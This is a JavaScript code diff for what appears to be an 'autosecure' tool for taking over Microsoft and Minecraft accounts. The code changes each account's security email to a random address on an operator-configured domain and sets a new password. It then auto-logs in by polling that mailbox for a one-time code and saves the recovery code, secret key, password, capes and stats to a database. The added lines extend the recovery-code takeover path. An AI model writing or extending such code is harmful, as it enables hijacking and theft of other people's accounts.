@@ -173,9 +173,16 @@ async function secureWithOTP({ userId, email, otp, mcign }) {
     const uid = generateUid();
     const result = await secure(host, settings, uid, mcign);
 
+    if (result?.status === 'unauthed') {
+      return { success: false, error: 'Microsoft session was unauthenticated.' };
+    }
+    if (result?.email === 'No Minecraft!') {
+      return { success: false, error: 'No Minecraft profile detected (enable "Secure If No MC" in Securing Studio to force-secure).' };
+    }
+
     const inserted = await insertAccountRecord({
       uid,
-      username: result.oldName || result.newName || mcign || 'Secured Account',
+      username: result.oldName || result.newName || mcign || 'No Minecraft Profile',
       ownsmc: result.mc || 'Purchased',
       capes: Array.isArray(result.capes) ? result.capes.join(', ') : 'None',
       email: result.email || email,
@@ -206,13 +213,22 @@ async function secureWithRecoveryCode({ userId, email, recoveryCode, mcign }) {
   }
 
   const settings = getOrCreateUserSecureConfig(userId);
-  const config = getConfig();
-  const domain = getDefaultDomain();
+  const domain = settings?.domain || getDefaultDomain();
+  if (!domain) {
+    return { success: false, error: 'No security email domain configured. Set a domain in config.json or Securing Studio.' };
+  }
 
   try {
     const recoveryCodeSecure = require('../../../autosecure/utils/secure/recoveryCodeSecure');
+    const getCredentials = require('../../../autosecure/utils/info/getCredentials');
+    const sendotp = require('../../../autosecure/utils/secure/sendotp');
+    const { getEmailDescription } = require('../../../autosecure/utils/utils/getEmailDescription');
+    const login = require('../../../autosecure/utils/secure/login');
+    const secure = require('../../../autosecure/utils/secure/recodesecure');
+
     const secEmail = `${crypto.randomBytes(8).toString('hex')}@${domain}`;
     const password = crypto.randomBytes(8).toString('hex');
+    const startTime = Date.now();
 
     const data = await recoveryCodeSecure(email, recoveryCode, secEmail, password);
 
@@ -221,11 +237,58 @@ async function secureWithRecoveryCode({ userId, email, recoveryCode, mcign }) {
     if (data === 'invalid') return { success: false, error: 'Invalid Recovery Code' };
     if (data === 'same') return { success: false, error: 'Duplicate password or secEmail entered' };
     if (data?.error) return { success: false, error: data.error };
+    if (!data?.email2 || !data?.recoveryCode || !data?.secEmail || !data?.password) {
+      return { success: false, error: 'Invalid response from Microsoft recovery flow' };
+    }
+
+    // Step 2: Log into the recovered account via OTP sent to the new security email and run full recodesecure
+    let host = null;
+    try {
+      const profiles = await getCredentials(data.email2, true);
+      const secProof = profiles?.Credentials?.OtcLoginEligibleProofs?.[0];
+      if (secProof) {
+        const otpSent = await sendotp(data.email2, secProof.data);
+        if (otpSent) {
+          const deadline = Date.now() + 60000;
+          let code = null;
+          while (Date.now() < deadline) {
+            code = await getEmailDescription(startTime, data.secEmail, true).catch(() => null);
+            if (code) break;
+            await new Promise(r => setTimeout(r, 3000));
+          }
+          if (code) {
+            host = await login({ email: data.email2, id: secProof.data, code }, null);
+          }
+        }
+      }
+    } catch (_) {}
 
     const uid = generateUid();
+    if (host) {
+      const result = await secure(host, settings, uid, mcign);
+      if (result?.email === 'No Minecraft!') {
+        return { success: false, error: 'Recovery swap completed, but no Minecraft profile detected (enable "Secure If No MC" to save non-MC accounts).' };
+      }
+      await insertAccountRecord({
+        uid,
+        username: result.oldName || result.newName || mcign || 'No Minecraft Profile',
+        ownsmc: result.mc || 'Purchased',
+        capes: Array.isArray(result.capes) ? result.capes.join(', ') : 'None',
+        email: result.email || data.email2,
+        recoverycode: result.recoveryCode || data.recoveryCode,
+        secemail: result.secEmail || data.secEmail,
+        secretkey: result.secretkey || 'Disabled',
+        password: result.password || data.password,
+        stats: result.stats || null
+      }, userId);
+
+      return { success: true, uid, account: result };
+    }
+
+    // Fallback if OTP auto-login could not complete (e.g. MX/SMTP not receiving): save recovered credentials and inform caller
     await insertAccountRecord({
       uid,
-      username: mcign || data.email2 || 'Secured Account',
+      username: mcign || 'Recovered (Partial)',
       ownsmc: 'Pending Check',
       capes: 'None',
       email: data.email2 || email,
@@ -237,6 +300,8 @@ async function secureWithRecoveryCode({ userId, email, recoveryCode, mcign }) {
 
     return {
       success: true,
+      partial: true,
+      warning: 'Security email and password were updated, but OTP auto-login timed out before full Minecraft/profile securing could run.',
       uid,
       data
     };
@@ -273,16 +338,23 @@ async function secureWithZyger({ userId, email, password, secretKey, mcign }) {
     const uid = generateUid();
     if (host) {
       const result = await secure(host, settings, uid, mcign);
+      if (result?.status === 'unauthed') {
+        return { success: false, error: 'Microsoft session was unauthenticated.' };
+      }
+      if (result?.email === 'No Minecraft!') {
+        return { success: false, error: 'No Minecraft profile detected (enable "Secure If No MC" in Securing Studio to force-secure).' };
+      }
       await insertAccountRecord({
         uid,
-        username: result.oldName || result.newName || mcign || 'Secured Account',
+        username: result.oldName || result.newName || mcign || 'No Minecraft Profile',
         ownsmc: result.mc || 'Purchased',
         capes: Array.isArray(result.capes) ? result.capes.join(', ') : 'None',
         email: result.email || email,
         recoverycode: result.recoveryCode || 'N/A',
         secemail: result.secEmail || 'None',
-        secretkey: secretKey,
-        password: result.password || password
+        secretkey: result.secretkey || secretKey,
+        password: result.password || password,
+        stats: result.stats || null
       }, userId);
 
       return { success: true, uid, account: result };
